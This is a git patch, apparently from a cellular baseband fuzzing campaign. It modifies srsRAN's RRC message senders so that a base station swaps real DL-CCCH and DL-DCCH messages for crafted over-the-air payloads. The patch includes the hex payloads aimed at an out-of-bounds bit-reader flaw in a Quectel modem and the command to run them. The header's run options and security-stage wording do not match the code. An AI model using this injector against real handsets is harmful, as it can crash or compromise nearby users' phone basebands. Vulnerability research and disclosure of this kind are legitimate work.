@@ -1,0 +1,226 @@
+From: basescope OTA campaign <quectel@localhost>
+Subject: [PATCH] nr_sec_al.c:354 unsigned underflow via post-AS-SMC DL-DCCH
+
+Reproduces: nr_sec_al.c:354  exp=(outputLength <= a_msg_Ptr->no_buffer_ptr)  info=[buffer_len=4 error]
+Payload:    288089aa482f7cebcfcb77e80d3d0892000590 (19B)
+Run:        SRSRAN_DCCH_INJECT=1 SRSRAN_DCCH_INJECT_HEX=288089aa482f7cebcfcb77e80d3d0892000590 SRSRAN_DCCH_INJECT_SKIP=5
+
+NOTE: vulnerabilities 01,02,03,05,06,07 are all delivered by this SAME srsRAN RRC
+      injector.  Each ships a self-contained copy so that applying ONE patch reproduces
+      ONE finding.  Apply exactly one at a time to a pristine srsRAN checkout -- they
+      will conflict with each other if stacked.
+---
+diff --git a/lib/rrc/ue/rrc_ue_message_senders.cpp b/lib/rrc/ue/rrc_ue_message_senders.cpp
+index f25332e..1ee221d 100644
+--- a/lib/rrc/ue/rrc_ue_message_senders.cpp
++++ b/lib/rrc/ue/rrc_ue_message_senders.cpp
+@@ -24,11 +24,140 @@
+ #include "rrc_ue_impl.h"
+ #include "srsran/asn1/rrc_nr/dl_ccch_msg.h"
+ #include "srsran/asn1/rrc_nr/dl_dcch_msg.h"
++#include <atomic>
++#include <cstdio>
++#include <cctype>
++#include <cstdlib>
++#include <string>
++#include <string_view>
++#include <vector>
+ 
+ using namespace srsran;
+ using namespace srs_cu_cp;
+ using namespace asn1::rrc_nr;
+ 
++namespace {
++
++/// Research harness: env-gated replacement of a packed DL RRC PDU with raw, externally
++/// crafted bytes, for replaying basescope reproducers over the air.
++///
++/// The substitution happens AFTER ASN.1 packing and BEFORE the PDU is handed down the
++/// stack, so RLC/MAC framing is built normally around the crafted payload. That matters:
++/// replacing the whole MAC transport block instead makes the PDU un-parseable by the
++/// NRPHY DSP, which then hands it to the capped software demux rather than the normal
++/// path (measured 2026-08-07). Only the RRC payload is crafted here.
++///
++///   SRSRAN_RRC_INJECT=1            master gate (absent/0 -> no effect whatsoever)
++///   SRSRAN_RRC_INJECT_HEX=<hex>    payload bytes; default = basescope "ccch-oob"
++///   SRSRAN_RRC_INJECT_COUNT=<n>    number of DL-CCCH PDUs to replace (default 1)
++///
++/// Default payload 20 00 0e 04 00 20 is basescope vector `ccch-oob`: six bytes on
++/// DL-CCCH/Msg4 that reach FUN_901b968c, the UPER bit reader that decrements `remaining`
++/// and never tests it. It needs no security context, so it is delivered in the RRCSetup
++/// that answers the UE's very first RRCSetupRequest.
++class rrc_pdu_injector
++{
++public:
++  /// One instance per logical channel: DL-CCCH (SRSRAN_RRC_INJECT*) and pre-SMC DL-DCCH
++  /// (SRSRAN_DCCH_INJECT*). Kept separate so a run can arm one channel without the other.
++  rrc_pdu_injector(const char* gate_env,
++                   const char* hex_env,
++                   const char* count_env,
++                   const char* default_hex,
++                   const char* chan)
++  {
++    init(gate_env, hex_env, count_env, default_hex, chan);
++  }
++
++  bool armed() const { return remaining.load(std::memory_order_relaxed) > 0; }
++
++  /// Returns the crafted payload if a shot is available, else an empty vector.
++  std::vector<uint8_t> claim()
++  {
++    unsigned left = remaining.load(std::memory_order_relaxed);
++    do {
++      if (left == 0) {
++        return {};
++      }
++    } while (not remaining.compare_exchange_weak(left, left - 1, std::memory_order_relaxed));
++    return payload;
++  }
++
++  unsigned left() const { return remaining.load(std::memory_order_relaxed); }
++
++private:
++  void init(const char* gate_env, const char* hex_env, const char* count_env,
++            const char* default_hex, const char* chan)
++  {
++    const char* gate = std::getenv(gate_env);
++    if (gate == nullptr or std::string_view(gate) == "0") {
++      return;
++    }
++    srslog::basic_logger& logger = srslog::fetch_basic_logger("RRC");
++
++    std::string hex = default_hex;
++    if (const char* h = std::getenv(hex_env)) {
++      hex = h;
++    }
++    if (hex.size() % 2 != 0 or hex.empty()) {
++      logger.error("{} injection disabled. Cause: {} must be an even number of hex digits.", chan, hex_env);
++      return;
++    }
++    payload.reserve(hex.size() / 2);
++    for (size_t i = 0; i < hex.size(); i += 2) {
++      const std::string byte_str = hex.substr(i, 2);
++      if (not std::isxdigit(static_cast<unsigned char>(byte_str[0])) or
++          not std::isxdigit(static_cast<unsigned char>(byte_str[1]))) {
++        logger.error("{} injection disabled. Cause: '{}' is not valid hex.", chan, hex);
++        payload.clear();
++        return;
++      }
++      payload.push_back(static_cast<uint8_t>(std::strtoul(byte_str.c_str(), nullptr, 16)));
++    }
++
++    unsigned count = 1;
++    if (const char* c = std::getenv(count_env)) {
++      count = static_cast<unsigned>(std::strtoul(c, nullptr, 10));
++    }
++    remaining.store(count, std::memory_order_relaxed);
++
++    logger.warning("*** {} INJECTION ARMED *** {} crafted bytes will replace the next {} {} PDU(s). "
++                   "Payload: {:02x}. This is not a valid RRC message.",
++                   chan,
++                   payload.size(),
++                   count,
++                   chan,
++                   fmt::join(payload, ""));
++  }
++
++  std::vector<uint8_t> payload;
++  std::atomic<unsigned> remaining{0};
++};
++
++/// basescope `ccch-oob`: 6 bytes on DL-CCCH/Msg4 reaching FUN_901b968c.
++rrc_pdu_injector& ccch_injector()
++{
++  static rrc_pdu_injector inst(
++      "SRSRAN_RRC_INJECT", "SRSRAN_RRC_INJECT_HEX", "SRSRAN_RRC_INJECT_COUNT", "20000e040020", "DL-CCCH");
++  return inst;
++}
++
++/// basescope `dcchplain-oob`: 18 bytes on the PRE-SMC DL-DCCH path, same reader as
++/// ccch-oob. This route matters because it bypasses cell selection entirely -- the UE is
++/// already camped and attached, so unlike a crafted SIB1 (which makes the cell
++/// unselectable and gets the UE to reselect away) the payload is guaranteed to be parsed.
++rrc_pdu_injector& dcch_injector()
++{
++  static rrc_pdu_injector inst("SRSRAN_DCCH_INJECT",
++                               "SRSRAN_DCCH_INJECT_HEX",
++                               "SRSRAN_DCCH_INJECT_COUNT",
++                               "00f3c0344dbc9aba7f35c303200007fffffc",
++                               "DL-DCCH");
++  return inst;
++}
++
++} // namespace
++
+ void rrc_ue_impl::send_dl_ccch(const dl_ccch_msg_s& dl_ccch_msg)
+ {
+   // Pack DL CCCH msg.
+@@ -37,6 +166,32 @@ void rrc_ue_impl::send_dl_ccch(const dl_ccch_msg_s& dl_ccch_msg)
+   // Log Tx message
+   log_rrc_message(logger, Tx, pdu, dl_ccch_msg, srb_id_t::srb0, "CCCH DL");
+ 
++  if (std::getenv("SRSRAN_RRC_DUMP") != nullptr) {
++    std::string hex;
++    for (uint8_t b : pdu) { char t[3]; std::snprintf(t, sizeof(t), "%02x", b); hex += t; }
++    std::fprintf(stderr, "*** RRC DL-CCCH *** len=%u plaintext=%s\n", (unsigned)pdu.length(), hex.c_str());
++    std::fflush(stderr);
++  }
++
++  // Research hook: hand the crafted payload to the UE instead of the packed RRC message.
++  // Inert unless SRSRAN_RRC_INJECT=1; see rrc_pdu_injector above.
++  if (ccch_injector().armed()) {
++    std::vector<uint8_t> crafted = ccch_injector().claim();
++    if (not crafted.empty()) {
++      auto crafted_pdu = byte_buffer::create(span<const uint8_t>(crafted.data(), crafted.size()));
++      if (crafted_pdu.has_value()) {
++        logger.log_warning("*** RRC INJECTION *** replacing a {}-byte DL-CCCH PDU with {} crafted bytes ({} shot(s) "
++                       "left). The UE will decode this as DL-CCCH.",
++                       pdu.length(),
++                       crafted.size(),
++                       ccch_injector().left());
++        pdu = std::move(crafted_pdu.value());
++      } else {
++        logger.log_error("RRC injection skipped. Cause: could not allocate a byte_buffer for the crafted payload.");
++      }
++    }
++  }
++
+   // Send down the stack.
+   logger.log_debug(pdu.begin(), pdu.end(), "Tx {} PDU", srb_id_t::srb0);
+   f1ap_pdu_notifier.on_new_rrc_pdu(srb_id_t::srb0, std::move(pdu));
+@@ -55,6 +210,35 @@ void rrc_ue_impl::send_dl_dcch(srb_id_t srb_id, const dl_dcch_msg_s& dl_dcch_msg
+   // Log Tx message.
+   log_rrc_message(logger, Tx, pdu, dl_dcch_msg, srb_id, "DCCH DL");
+ 
++  if (std::getenv("SRSRAN_RRC_DUMP") != nullptr) {
++    std::string hex;
++    for (uint8_t b : pdu) { char t[3]; std::snprintf(t, sizeof(t), "%02x", b); hex += t; }
++    std::fprintf(stderr, "*** RRC DL-DCCH %s *** len=%u plaintext=%s\n",
++                 srb_id == srb_id_t::srb1 ? "SRB1" : "SRB2", (unsigned)pdu.length(), hex.c_str());
++    std::fflush(stderr);
++  }
++
++  // Research hook: replace the RRC payload before PDCP packing, so PDCP framing (and,
++  // pre-SMC, NIA0/NEA0 with a zero MAC-I) is applied normally around the crafted bytes.
++  // Inert unless SRSRAN_DCCH_INJECT=1; see dcch_injector() above.
++  if (dcch_injector().armed()) {
++    std::vector<uint8_t> crafted = dcch_injector().claim();
++    if (not crafted.empty()) {
++      auto crafted_pdu = byte_buffer::create(span<const uint8_t>(crafted.data(), crafted.size()));
++      if (crafted_pdu.has_value()) {
++        logger.log_warning("*** DL-DCCH INJECTION *** replacing a {}-byte {} PDU with {} crafted bytes ({} shot(s) "
++                           "left).",
++                           pdu.length(),
++                           srb_id,
++                           crafted.size(),
++                           dcch_injector().left());
++        pdu = std::move(crafted_pdu.value());
++      } else {
++        logger.log_error("DL-DCCH injection skipped. Cause: byte_buffer allocation failed.");
++      }
++    }
++  }
++
+   // Pack PDCP PDU and send down the stack.
+   auto pdcp_packing_result = context.srbs.at(srb_id).pack_rrc_pdu(std::move(pdu));
+   if (!pdcp_packing_result.is_successful()) {
